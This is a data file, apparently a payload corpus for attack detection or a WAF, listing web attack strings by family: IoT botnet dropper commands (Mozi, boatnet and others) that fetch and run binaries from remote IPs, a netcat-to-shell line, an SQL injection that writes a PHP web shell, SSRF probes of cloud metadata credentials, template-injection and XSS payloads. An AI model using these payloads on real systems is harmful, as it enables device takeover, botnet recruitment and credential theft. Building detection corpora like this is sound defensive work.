+{"value": "/api;/actuator/env", "family": "shell", "where": "path", "group": "shell;/actuator/env"}
+{"value": "/gateway;/actuator/env", "family": "shell", "where": "path", "group": "shell;/actuator/env"}
+{"value": "data:text/plain;base64,PD9waHAgc3lzdGVtKCd3aG9hbWknKTs/Pg==", "family": "shell", "where": "query", "group": "shell;base0,T/pg=="}
+{"value": "%3Bcd /tmp || cd /var/run || cd /mnt || cd /root || cd /%3B wget http://203.0.113.115/tbkdvr.sh%3B chmod 777 tbkdvr.sh%3B sh tbkdvr.sh%3B tftp 203.0.113.115 -c get tbkdvr1.sh%3B chmod 777 tbkdvr1.sh%3B sh tbkdvr1.sh%3B tftp -r tbkdvr2.sh -g 203.0.113.115%3B chmod 777 tbkdvr2.sh%3B sh tbkdvr2.sh%3B ftpget -v -u anonymous -p anonymous -P 21 203.0.113.115 tbkdvr1.sh tbkdvr1.sh%3B sh tbkdvr1.sh%3B rm -rf tbkdvr.sh tbkdvr1.sh tbkdvr2.sh tbkdvr1.sh", "family": "shell", "where": "query", "group": "shell;cd /tmp || cd /var/run || cd /mnt || cd"}
+{"value": "rm -rf cat.sh%3Bcd /tmp%3B wget http://203.0.113.21:36695/cat.sh -O- | sh%3B curl -O http://203.0.113.21:36695/cat.sh%3B chmod 777 cat.sh%3B sh cat.sh", "family": "shell", "where": "query", "group": "shell;cd /tmp; wget http://0.0.0.0:0/cat.sh -"}
+{"value": "/actuator/;env", "family": "shell", "where": "path", "group": "shell;env"}
+{"value": "cd /tmp%3Bpkill -9 bin.arm7%3Brm -rf build.armv7l%3Bwget http://203.0.113.206/ns/build.armv7l%3Bchmod 777 build.armv7l%3B./build.armv7l nasdevice.armv7l%3Brm -rf build.armv7l", "family": "shell", "where": "query", "group": "shell;pkill -0 bin.arm0;rm -rf build.armv0l;w"}
+{"value": "cd /tmp;rm -rf *;wget 203.0.113.72/jaws;sh /tmp/jaws", "family": "shell", "where": "query", "group": "shell;rm -rf *;wget 0.0.0.0/jaws;sh /tmp/jaws"}
+{"value": "cd /tmp;rm -rf *;wget 203.0.113.87/jaws;sh /tmp/jaws", "family": "shell", "where": "query", "group": "shell;rm -rf *;wget 0.0.0.0/jaws;sh /tmp/jaws"}
+{"value": "cd /tmp;rm -rf *;wget http://203.0.113.3/l7vmra;chmod 777 l7vmra;/tmp/l7vmra", "family": "shell", "where": "query", "group": "shell;rm -rf *;wget http://0.0.0.0/l0vmra;chm"}
+{"value": "cd /tmp;rm -rf *;wget http://203.0.113.144:38600/Mozi.a;chmod 777 Mozi.a;/tmp/Mozi.a jaws", "family": "shell", "where": "query", "group": "shell;rm -rf *;wget http://0.0.0.0:0/mozi.a;c"}
+{"value": "cd /tmp;rm -rf *;wget http://203.0.113.182:34682/Mozi.a;chmod 777 Mozi.a;/tmp/Mozi.a jaws", "family": "shell", "where": "query", "group": "shell;rm -rf *;wget http://0.0.0.0:0/mozi.a;c"}
+{"value": "cd /tmp;rm -rf *;wget http://203.0.113.207:39444/Mozi.a;chmod 777 Mozi.a;/tmp/Mozi.a jaws", "family": "shell", "where": "query", "group": "shell;rm -rf *;wget http://0.0.0.0:0/mozi.a;c"}
+{"value": "cd /tmp;rm -rf j;nohup wget http:/\\/203.0.113.2/jaws.sh;chmod 777 *;./jaws.sh", "family": "shell", "where": "query", "group": "shell;rm -rf j;nohup wget http:/\\/0.0.0.0/jaw"}
+{"value": "cd /tmp;rm -rf j;nohup wget http:/\\/203.0.113.2/x86;chmod 777 *;./x86 x86;cd /tmp;rm -rf j;nohup wget http:/\\/203.0.113.2/arm7;chmod 777 *;./arm7 arm7;cd /tmp;rm -rf j;nohup wget http:/\\/203.0.113.2/arm4;chmod 777 *;./arm4 arm4;cd /tmp;rm -rf j;nohup wget http:/\\/203.0.113.2/arm5;chmod 777 *;./arm5 arm5", "family": "shell", "where": "query", "group": "shell;rm -rf j;nohup wget http:/\\/0.0.0.0/x0;"}
+{"value": "cd /tmp%3Brm -rf neon.arm7%3B wget http://203.0.113.107/dwrioej/neon.arm7%3B chmod 777 neon.arm7%3B ./neon.arm7 router1", "family": "shell", "where": "query", "group": "shell;rm -rf neon.arm0; wget http://0.0.0.0/d"}
+{"value": "cd /tmp%3Brm arm7.urbotnetisass%3B wget http://203.0.113.155/arm7.urbotnetisass%3B chmod 777 *%3B ./arm7.urbotnetisass tbk", "family": "shell", "where": "query", "group": "shell;rm arm0.urbotnetisass; wget http://0.0."}
+{"value": "cd /tmp%3Brm arm7%3B wget http://203.0.113.115/arm7%3B chmod 777 *%3B ./arm7 tbkdvr", "family": "shell", "where": "query", "group": "shell;rm arm0; wget http://0.0.0.0/arm0; chmo"}
+{"value": "cd /tmp%3Brm arm7%3B wget http://203.0.113.163/arm7%3B chmod 777 *%3B ./arm7 tbk", "family": "shell", "where": "query", "group": "shell;rm arm0; wget http://0.0.0.0/arm0; chmo"}
+{"value": "cd /tmp%3Brm arm7%3B wget http://203.0.113.21:36695/arm7%3B chmod 777 arm7%3B ./arm7", "family": "shell", "where": "query", "group": "shell;rm arm0; wget http://0.0.0.0:0/arm0; ch"}
+{"value": "cd /tmp%3Brm arm7%3Bsh -c \"route add -host 203.0.113.148 reject%3B route add -host 203.0.113.148 gw 203.0.113.148\"%3B wget http://203.0.113.2/arm7%3B chmod 777 *%3B ./arm7 tbk", "family": "shell", "where": "query", "group": "shell;rm arm0;sh -c \"route add -host 0.0.0.0 "}
+{"value": "cd /tmp%3Brm axis.arm7l%3B wget http://203.0.113.191/axe/axis.arm7l%3B chmod %2Bx axis.arm7l%3B ./axis.arm7l tbk", "family": "shell", "where": "query", "group": "shell;rm axis.arm0l; wget http://0.0.0.0/axe/"}
+{"value": "cd /tmp%3Brm boatnet.arm7%3B wget http://203.0.113.166/hiddenbin/boatnet.arm7%3B chmod 777 *%3B ./boatnet.arm7 tbk", "family": "shell", "where": "query", "group": "shell;rm boatnet.arm0; wget http://0.0.0.0/hi"}
+{"value": "cd /tmp%3Brm boatnet.arm7%3B wget http://203.0.113.30/hiddenbin/boatnet.arm7%3B chmod 777 *%3B ./boatnet.arm7 tbk", "family": "shell", "where": "query", "group": "shell;rm boatnet.arm0; wget http://0.0.0.0/hi"}
+{"value": "cd /tmp%3Brm boatnet.arm7%3B wget http://203.0.113.51/hiddenbin/boatnet.arm7%3B chmod 777 *%3B ./boatnet.arm7 tbk", "family": "shell", "where": "query", "group": "shell;rm boatnet.arm0; wget http://0.0.0.0/hi"}
+{"value": "cd /tmp%3Brm data.arm7%3B wget http://203.0.113.69/data.arm7%3B chmod 777 *%3B ./data.arm7", "family": "shell", "where": "query", "group": "shell;rm data.arm0; wget http://0.0.0.0/data."}
+{"value": "cd /tmp;rm karm karm7;wget http:/\\/203.0.113.40/karm7;chmod 777 karm7;./karm7 jaws;wget http:/\\/203.0.113.40/karm4;chmod 777 karm4;./karm4 jaws", "family": "shell", "where": "query", "group": "shell;rm karm karm0;wget http:/\\/0.0.0.0/karm"}
+{"value": "cd /tmp%3Bwget http://203.0.113.38/jaws.sh%3Bcurl -O http://203.0.113.38/jaws.sh%3B chmod 777 jaws.sh%3Bsh jaws.sh%3Brm -rf jaws.sh", "family": "shell", "where": "query", "group": "shell;wget http://0.0.0.0/jaws.sh;curl -o htt"}
+{"value": "rm -rf /tmp/*;wget http://203.0.113.101:55557/Mozi.m -O /tmp/netgear;sh netgear", "family": "shell", "where": "query", "group": "shell;wget http://0.0.0.0:0/mozi.m -o /tmp/ne"}
+{"value": "rm -rf /tmp/*;wget http://203.0.113.246:34277/Mozi.m -O /tmp/netgear;sh netgear", "family": "shell", "where": "query", "group": "shell;wget http://0.0.0.0:0/mozi.m -o /tmp/ne"}
+{"value": "rm -rf /tmp/*;wget http://203.0.113.43:44476/Mozi.m -O /tmp/netgear;sh netgear", "family": "shell", "where": "query", "group": "shell;wget http://0.0.0.0:0/mozi.m -o /tmp/ne"}
+{"value": "/cgi-bin/;wget${IFS}http://203.0.113.144/shadow.sh${IFS}-O${IFS}/tmp/s;${IFS}sh${IFS}/tmp/s", "family": "shell", "where": "path", "group": "shell;wget${ifs}http://0.0.0.0/shadow.sh${ifs"}
+{"value": "/cgi-bin/;wget${IFS}http:/203.0.113.109/shadow/bins/binary.sh${IFS}-O${IFS}binary.sh&echo${IFS}", "family": "shell", "where": "path", "group": "shell;wget${ifs}http:/0.0.0.0/shadow/bins/bin"}
+{"value": "/bin/busybox wget -O- http://203.0.113.86/file/bbl.sh | /bin/busybox sh", "family": "shell", "where": "query", "group": "shell| /bin/busybox sh"}
+{"value": "12345|busybox wget -O- http://203.0.113.28/rondo.netgearr.sh|sh\n", "family": "shell", "where": "query", "group": "shell|busybox wget -o- http://0.0.0.0/rondo.n"}
+{"value": "12345|cd /tmp%3B wget -q -O binary.sh http://203.0.113.109/shadow/bins/binary.sh%3B busybox wget -q -O binary.sh http://203.0.113.109/shadow/bins/binary.sh%3B curl -fsSL -o binary.sh http://203.0.113.109/shadow/bins/binary.sh%3B sh binary.sh", "family": "shell", "where": "query", "group": "shell|cd /tmp; wget -q -o binary.sh http://0."}
+{"value": "nc 203.0.113.206 31337|sh%3B", "family": "shell", "where": "query", "group": "shell|sh;"}
+{"value": "12345|wget http://203.0.113.144/shadow.sh -O /tmp/s%3B sh /tmp/s", "family": "shell", "where": "query", "group": "shell|wget http://0.0.0.0/shadow.sh -o /tmp/s"}
+{"value": "12345|wget http://203.0.113.109/shadow/bins/binary.sh -O /tmp/binary.sh%3B chmod 777 /tmp/binary.sh%3B sh /tmp/binary.sh", "family": "shell", "where": "query", "group": "shell|wget http://0.0.0.0/shadow/bins/binary."}
+{"value": "cd /tmp || cd /var/run || cd /mnt || cd /root || cd /%3B wget http://203.0.113.115/tbkdvr.sh%3B chmod 777 tbkdvr.sh%3B sh tbkdvr.sh%3B tftp 203.0.113.115 -c get tbkdvr1.sh%3B chmod 777 tbkdvr1.sh%3B sh tbkdvr1.sh%3B tftp -r tbkdvr2.sh -g 203.0.113.115%3B chmod 777 tbkdvr2.sh%3B sh tbkdvr2.sh%3B ftpget -v -u anonymous -p anonymous -P 21 203.0.113.115 tbkdvr1.sh tbkdvr1.sh%3B sh tbkdvr1.sh%3B rm -rf tbkdvr.sh tbkdvr1.sh tbkdvr2.sh tbkdvr1.sh", "family": "shell", "where": "query", "group": "shell|| cd /var/run || cd /mnt || cd /root ||"}
+{"value": "%2522%2529%2520union%2520all%2520select%25201%252Ctable%255fname%2520from%2520information%255fschema%252etables%253B%2500", "family": "sql", "where": "query", "group": "sql\") union all select 0,table_name from in"}
+{"value": "x' AND (SELECT 1 FROM (SELECT(system('echo PD9waHAgc3lzdGVtKCRfR0VUWydjJ10pOyA/Pg%3D%3D | base64 -d > /var/www/html/admin/cmd.php')))a)-- -", "family": "sql", "where": "query", "group": "sql' and (select 0 from (select(system('ech"}
+{"value": "http://127.0.0.1", "family": "ssrf", "where": "query", "group": "ssrfhttp://0.0.0.0"}
+{"value": "http://169.254.169.254/", "family": "ssrf", "where": "query", "group": "ssrfhttp://0.0.0.0/"}
+{"value": "http://169.254.169.254/latest/meta-data/", "family": "ssrf", "where": "query", "group": "ssrfhttp://0.0.0.0/latest/meta-data/"}
+{"value": "http://127.0.0.1:80", "family": "ssrf", "where": "query", "group": "ssrfhttp://0.0.0.0:0"}
+{"value": "http://localhost", "family": "ssrf", "where": "query", "group": "ssrfhttp://localhost"}
+{"value": "query MyQuery{getSecret(url:\"http://169.254.169.254/latest/meta-data/iam/security-credentials/\")}", "family": "ssrf", "where": "query", "group": "ssrf{getsecret(url:\"http://0.0.0.0/latest/me"}
+{"value": "${1234*2}", "family": "template", "where": "query", "group": "template${0*0}"}
+{"value": "${7*7}", "family": "template", "where": "query", "group": "template${0*0}"}
+{"value": "{{7*7}}", "family": "template", "where": "query", "group": "template{{0*0}}"}
+{"value": "{{=it.constructor.constructor('alert(1)')()}}", "family": "template", "where": "query", "group": "template{{=it.constructor.constructor('alert(0)'"}
+{"value": "{{constructor.constructor('alert(1)')()}}", "family": "template", "where": "query", "group": "template{{constructor.constructor('alert(0)')()}"}
+{"value": "{{constructor.constructor('whoami')()}}", "family": "template", "where": "query", "group": "template{{constructor.constructor('whoami')()}}"}
+{"value": "{{phpinfo()}}", "family": "template", "where": "query", "group": "template{{phpinfo()}}"}
+{"value": "{{range.__class__}}", "family": "template", "where": "query", "group": "template{{range.__class__}}"}
+{"value": "alert(1)", "family": "xss", "where": "query", "group": "xss(0)"}
+{"value": "javascript:alert(1)", "family": "xss", "where": "query", "group": "xss(0)"}
+{"value": "javascript:alert(document.domain)", "family": "xss", "where": "query", "group": "xss(document.domain)"}
+{"value": "<script>alert(1)</script>", "family": "xss", "where": "query", "group": "xss<script>alert(0)</script>"}
